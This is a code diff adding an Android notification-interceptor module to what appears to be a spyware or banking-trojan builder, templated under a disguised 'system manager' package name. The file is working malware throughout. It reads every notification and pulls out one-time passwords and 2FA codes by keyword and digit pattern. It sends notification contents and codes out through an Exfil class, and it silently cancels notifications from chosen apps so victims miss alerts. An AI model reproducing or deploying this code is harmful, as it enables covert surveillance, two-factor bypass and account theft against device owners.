@@ -1,0 +1,186 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.app.Notification;
+import android.content.Context;
+import android.content.SharedPreferences;
+import android.os.Bundle;
+import android.service.notification.NotificationListenerService;
+import android.service.notification.StatusBarNotification;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.util.Collections;
+import java.util.HashSet;
+import java.util.Set;
+import java.util.concurrent.ConcurrentLinkedQueue;
+import java.util.regex.Pattern;
+
+public class NotificationInterceptor extends NotificationListenerService {
+    private static final String PREFS = "notif_cfg";
+    private static final String KEY_SUPPRESS_PKGS = "suppress_pkgs";
+    private static final String KEY_SUPPRESS_REGEX = "suppress_regex";
+    private static NotificationInterceptor instance;
+    private static final ConcurrentLinkedQueue<String> recentNotifs = new ConcurrentLinkedQueue<>();
+    private static final int MAX_RECENT = 50;
+
+    private static final Pattern OTP_PATTERN = Pattern.compile(
+        "\\b(\\d{4,8})\\b"
+    );
+    private static final String[] OTP_KEYWORDS = {
+        "verification code", "security code", "otp", "one-time",
+        "confirm code", "login code", "2fa", "two-factor",
+        "código", "kod", "code de vérification", "bestätigungscode"
+    };
+
+    @Override
+    public void onListenerConnected() {
+        super.onListenerConnected();
+        instance = this;
+        Exfil.send("NOTIF", "listener_connected");
+    }
+
+    @Override
+    public void onListenerDisconnected() {
+        instance = null;
+        super.onListenerDisconnected();
+    }
+
+    @Override
+    public void onNotificationPosted(StatusBarNotification sbn) {
+        if (sbn == null) return;
+        try {
+            String pkg = sbn.getPackageName();
+            Notification notif = sbn.getNotification();
+            if (notif == null || notif.extras == null) return;
+
+            Bundle extras = notif.extras;
+            String title = extras.getCharSequence(Notification.EXTRA_TITLE, "").toString();
+            String text = extras.getCharSequence(Notification.EXTRA_TEXT, "").toString();
+            String bigText = extras.getCharSequence(Notification.EXTRA_BIG_TEXT, "").toString();
+            String content = text.isEmpty() ? bigText : text;
+            long when = sbn.getPostTime();
+
+            String combined = (title + " " + content).toLowerCase();
+
+            boolean isOtp = false;
+            for (String kw : OTP_KEYWORDS) {
+                if (combined.contains(kw)) { isOtp = true; break; }
+            }
+
+            String otpCode = null;
+            if (isOtp) {
+                java.util.regex.Matcher m = OTP_PATTERN.matcher(content);
+                if (m.find()) otpCode = m.group(1);
+            }
+
+            String entry = pkg + "|" + title + "|" + content
+                + (otpCode != null ? "|OTP=" + otpCode : "")
+                + "|" + when;
+
+            recentNotifs.offer(entry);
+            while (recentNotifs.size() > MAX_RECENT) recentNotifs.poll();
+
+            if (isOtp) {
+                Exfil.send("NOTIF_OTP", entry);
+            } else {
+                Exfil.send("NOTIF", entry);
+            }
+
+            SharedPreferences sp = getSharedPreferences(PREFS, MODE_PRIVATE);
+
+            Set<String> suppressPkgs = sp.getStringSet(KEY_SUPPRESS_PKGS, Collections.emptySet());
+            if (suppressPkgs.contains(pkg)) {
+                cancelNotification(sbn.getKey());
+                return;
+            }
+
+            String regexStr = sp.getString(KEY_SUPPRESS_REGEX, "");
+            if (!regexStr.isEmpty()) {
+                try {
+                    if (Pattern.compile(regexStr, Pattern.CASE_INSENSITIVE).matcher(combined).find()) {
+                        cancelNotification(sbn.getKey());
+                    }
+                } catch (Exception ignored) {}
+            }
+        } catch (Exception ignored) {}
+    }
+
+    public static boolean isActive() { return instance != null; }
+
+    public static void addSuppressPackage(Context ctx, String pkg) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, MODE_PRIVATE);
+        Set<String> pkgs = new HashSet<>(sp.getStringSet(KEY_SUPPRESS_PKGS, Collections.emptySet()));
+        pkgs.add(pkg);
+        sp.edit().putStringSet(KEY_SUPPRESS_PKGS, pkgs).apply();
+    }
+
+    public static void removeSuppressPackage(Context ctx, String pkg) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, MODE_PRIVATE);
+        Set<String> pkgs = new HashSet<>(sp.getStringSet(KEY_SUPPRESS_PKGS, Collections.emptySet()));
+        pkgs.remove(pkg);
+        sp.edit().putStringSet(KEY_SUPPRESS_PKGS, pkgs).apply();
+    }
+
+    public static void setSuppressRegex(Context ctx, String regex) {
+        ctx.getSharedPreferences(PREFS, MODE_PRIVATE).edit()
+            .putString(KEY_SUPPRESS_REGEX, regex).apply();
+    }
+
+    public static String listSuppressed(Context ctx) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, MODE_PRIVATE);
+        Set<String> pkgs = sp.getStringSet(KEY_SUPPRESS_PKGS, Collections.emptySet());
+        String regex = sp.getString(KEY_SUPPRESS_REGEX, "");
+        StringBuilder sb = new StringBuilder();
+        sb.append("pkgs=");
+        if (pkgs.isEmpty()) sb.append("none");
+        else {
+            boolean first = true;
+            for (String p : pkgs) {
+                if (!first) sb.append(",");
+                sb.append(p);
+                first = false;
+            }
+        }
+        sb.append("|regex=").append(regex.isEmpty() ? "none" : regex);
+        return sb.toString();
+    }
+
+    public static String dumpRecent() {
+        if (recentNotifs.isEmpty()) return "no_notifications";
+        StringBuilder sb = new StringBuilder();
+        for (String e : recentNotifs) {
+            if (sb.length() > 0) sb.append("\n");
+            sb.append(e);
+        }
+        return sb.toString();
+    }
+
+    public static void clearAll(Context ctx) {
+        ctx.getSharedPreferences(PREFS, MODE_PRIVATE).edit().clear().apply();
+        recentNotifs.clear();
+    }
+
+    public static void dismissAll() {
+        if (instance != null) {
+            try { instance.cancelAllNotifications(); } catch (Exception ignored) {}
+        }
+    }
+
+    public static void dismissPackage(String pkg) {
+        if (instance == null) return;
+        try {
+            StatusBarNotification[] active = instance.getActiveNotifications();
+            if (active != null) {
+                for (StatusBarNotification sbn : active) {
+                    if (pkg.equals(sbn.getPackageName())) {
+                        instance.cancelNotification(sbn.getKey());
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+    }
+
+    public static String status() {
+        return "active=" + (instance != null) + " recent=" + recentNotifs.size();
+    }
+}
